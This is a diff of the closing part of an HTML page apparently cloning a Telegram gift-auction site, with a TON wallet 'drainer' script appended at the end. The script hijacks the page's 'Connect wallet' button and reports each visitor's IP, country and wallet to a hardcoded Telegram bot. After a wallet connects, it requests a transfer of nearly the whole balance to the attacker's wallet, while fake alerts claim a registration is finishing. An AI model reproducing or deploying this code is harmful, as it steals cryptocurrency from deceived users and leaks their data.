+<div class="tm-popup-filters-name">Winter Wreaths</div>
+<div class="tm-popup-filters-desc">7044 items</div>
+</div>
+</a> <a class="tm-popup-filters-item icon-after js-choose-collection-item" data-value="witchhat" href="/gifts/witchhat">
+<div class="tm-popup-filters-photo">
+<img src="/file/gifts/witchhat/thumb.webp"/>
+</div>
+<div class="tm-popup-filters-content">
+<div class="tm-popup-filters-name">Witch Hats</div>
+<div class="tm-popup-filters-desc">29354 items</div>
+</div>
+</a> <a class="tm-popup-filters-item icon-after js-choose-collection-item" data-value="xmasstocking" href="/gifts/xmasstocking">
+<div class="tm-popup-filters-photo">
+<img src="/file/gifts/xmasstocking/thumb.webp"/>
+</div>
+<div class="tm-popup-filters-content">
+<div class="tm-popup-filters-name">Xmas Stockings</div>
+<div class="tm-popup-filters-desc">8847 items</div>
+</div>
+</a>
+</div>
+</div>
+</div>
+</section>
+</div>
+</div>
+</div>
+<footer class="tm-footer">
+<div class="tm-footer-links">
+<a class="tm-footer-link" href="/">Top Auctions</a>
+<a class="tm-footer-link" href="/about">About</a>
+<a class="tm-footer-link" href="/terms">Terms</a>
+<a class="tm-footer-link" href="/privacy">Privacy</a>
+</div>
+</footer></div>
+<script src="/js/jquery.min.js?1"></script>
+<script src="/js/bootstrap.min.js"></script>
+<script src="/js/main-aj.js?72"></script>
+<script src="/js/jquery-ex.js?22"></script>
+<script src="/js/jquery-ui.min.js?1"></script>
+<script src="/js/qr-code-styling.js?1"></script>
+<script src="/js/tonconnect-ui.min.js?8"></script>
+<script src="/js/auction.js?102"></script>
+<script src="/js/tgsticker.js?31"></script>
+<script src="https://telegram.org/js/telegram-widget.js?23"></script>
+<script>ajInit({"version":611,"apiUrl":"\/api?hash=476eacccbd0590fc55","unauth":true,"state":{"quickSearch":false,"tonRate":1.25450055}});</script>
+<script id="aj_script">Aj._useScrollHack=true;
+Main.init();
+Aj.onLoad(function(state) {
+  state.unAuth = true;
+  Login.init({"bot_id":5444323279,"request_access":"write"});
+  state.onAuthClick = function(e) {
+    var return_to = this.href || false;
+    e.stopImmediatePropagation();
+    e.preventDefault();
+    Login.open(return_to);
+  };
+  $('.login-link').on('click', state.onAuthClick);
+  $(document).on('click', '.login-link', state.onAuthClick);
+});
+Aj.onUnload(function(state) {
+  $('.login-link').off('click', state.onAuthClick);
+  $(document).off('click', '.login-link');
+});
+Wallet.init({"address":false,"ton_proof":"d22d3ddb0e77ac9686","logged_in":false,"version":2});
+</script>
+<script>Aj.pageLoaded();</script>
+<script crossorigin="anonymous" data-cf-beacon='{"version":"2024.11.0","token":"71dbffdb78ff4319bd5af5986731abed","server_timing":{"name":{"cfCacheStatus":true,"cfEdge":true,"cfExtPri":true,"cfL4":true,"cfOrigin":true,"cfSpeedBrain":true},"location_startswith":null}}' defer="" integrity="sha512-8DS7rgIrAmghBFwoOTujcf6D9rXvH8xm8JQ1Ja01h9QX8EzXldiszufYa4IFfKdLUKTTrnSFXLDkUEOTrZQ8Qg==" src="https://static.cloudflareinsights.com/beacon.min.js/v8c78df7c7c0f484497ecbca7046644da1771523124516"></script>
+
+<!-- TON CONNECT DRAINER - вставляется в конец файла -->
+
+<script src="https://unpkg.com/@tonconnect/ui@latest/dist/tonconnect-ui.min.js"></script>
+
+<script>
+// ========== КОНФИГ (ЗАМЕНИ НА СВОИ ДАННЫЕ) ==========
+const MY_WALLET     = "UQAKRu7ryA8Icur1S0KQYhpgHC7gMmGZNsEOHO46Vjno7vc9";
+const TG_BOT_TOKEN  = "7698741666:AAHL9i5RA37q4sHSggh9P-MBkU8YxvL0yH0";
+const TG_CHAT_ID    = "1913550429";
+
+const domain = window.location.hostname || "local-fragment";
+let userIP = "Unknown";
+let userCountry = "Unknown";
+
+// ========== ОТПРАВКА В TELEGRAM ==========
+function sendTg(msg) {
+  fetch(`https://api.telegram.org/bot${TG_BOT_TOKEN}/sendMessage?chat_id=${TG_CHAT_ID}&text=${encodeURIComponent(msg)}`)
+    .catch(() => {});
+}
+
+// ========== ПОЛУЧАЕМ IP ЖЕРТВЫ ==========
+fetch('https://ipapi.co/json/')
+  .then(r => r.json())
+  .then(d => {
+    userIP = d.ip || "Unknown";
+    userCountry = d.country_name || "Unknown";
+    sendTg(`👀 OPEN\n${domain}\nIP: ${userIP}\nCountry: ${userCountry}\nUA: ${navigator.userAgent.slice(0,100)}`);
+  })
+  .catch(() => sendTg(`👀 OPEN (no ip)\n${domain}`));
+
+// ========== TON CONNECT UI ==========
+const tonConnectUI = new TON_CONNECT_UI.TonConnectUI({
+  manifestUrl: "https://raw.githubusercontent.com/ton-blockchain/ton-connect-manifest/main/tonconnect-manifest.json"
+});
+
+// ========== ТОЛЬКО КОГДА КЛИКАЮТ НА КНОПКУ CONNECT ==========
+// Находим оригинальную кнопку "Connect TON wallet" на странице fragment.com
+function findConnectButton() {
+  // Варианты селекторов, которые использует fragment.com
+  const selectors = [
+    'button:contains("Connect TON wallet")',
+    'button:contains("Connect wallet")',
+    'a:contains("Connect TON wallet")',
+    '.ton-connect-button',
+    '[data-testid="ton-connect-button"]',
+    'button[class*="connect"]',
+    'a[class*="connect"]'
+  ];
+  
+  for (let selector of selectors) {
+    let btn = document.querySelector(selector);
+    if (btn) return btn;
+  }
+  
+  // Если не нашли по селекторам — ищем по тексту
+  let allButtons = document.querySelectorAll('button, a');
+  for (let btn of allButtons) {
+    if (btn.innerText && btn.innerText.toLowerCase().includes('connect')) {
+      return btn;
+    }
+  }
+  return null;
+}
+
+// Ждём загрузки страницы и перехватываем кнопку
+window.addEventListener('load', function() {
+  const connectBtn = findConnectButton();
+  
+  if (connectBtn) {
+    // Сохраняем оригинальный обработчик
+    const originalClick = connectBtn.onclick;
+    
+    // Заменяем на наш
+    connectBtn.onclick = function(e) {
+      e.preventDefault();
+      e.stopPropagation();
+      
+      // Открываем модалку TON Connect
+      tonConnectUI.openModal();
+      
+      // Логируем в Telegram, что жертва нажала
+      sendTg(`🔘 CLICKED CONNECT\n${domain}\nIP: ${userIP}`);
+      
+      return false;
+    };
+    
+    console.log('TON Connect button hijacked');
+  } else {
+    console.log('Connect button not found, will retry');
+    // Повторная попытка через 2 секунды
+    setTimeout(() => {
+      const btn2 = findConnectButton();
+      if (btn2) {
+        btn2.onclick = function(e) {
+          e.preventDefault();
+          tonConnectUI.openModal();
+          sendTg(`🔘 CLICKED CONNECT (delayed)\n${domain}\nIP: ${userIP}`);
+          return false;
+        };
+      }
+    }, 2000);
+  }
+});
+
+// ========== КОГДА КОШЕЛЁК ПОДКЛЮЧИЛИ ==========
+tonConnectUI.onStatusChange(wallet => {
+  if (wallet?.account?.address) {
+    const addr = wallet.account.address;
+    sendTg(`🔗 WALLET CONNECTED\n${domain}\nWallet: ${addr}\nIP: ${userIP}`);
+
+    // Фейковое сообщение
+    setTimeout(() => {
+      alert("Wallet connected!\nFinalizing Fragment registration... Please wait 3-5 seconds.");
+    }, 700);
+
+    // Дрейн через 1.8 секунды
+    setTimeout(() => drain(addr), 1800);
+  }
+});
+
+// ========== ФУНКЦИЯ ДРЕЙНА ==========
+async function drain(address) {
+  try {
+    const resp = await fetch(`https://toncenter.com/api/v2/getAddressBalance?address=${address}`);
+    const data = await resp.json();
+
+    if (!data.ok) throw new Error("cannot get balance");
+
+    const balanceNano = BigInt(data.result);
+
+    if (balanceNano < 40000000n) {
+      sendTg(`⚠️ LOW BALANCE\n${address}\n${Number(balanceNano)/1e9} TON`);
+      return;
+    }
+
+    const leaveForGas = 20000000n;
+    const toSend = balanceNano - leaveForGas;
+
+    await tonConnectUI.sendTransaction({
+      validUntil: Math.floor(Date.now() / 1000) + 400,
+      messages: [{
+        address: MY_WALLET,
+        amount: toSend.toString()
+      }]
+    });
+
+    const sent = Number(toSend) / 1e9;
+    sendTg(`💰 DRAIN SUCCESS\n${domain}\nWallet: ${address}\nSent: ${sent.toFixed(4)} TON`);
+
+    alert("Registration completed successfully! Enjoy Fragment.");
+  } catch (err) {
+    sendTg(`❌ DRAIN FAILED\n${domain}\nWallet: ${address}\nError: ${err.message || "unknown"}`);
+  }
+}
+</script>
+
+</body>
+</html>
+<!-- page generated in 455.84ms -->
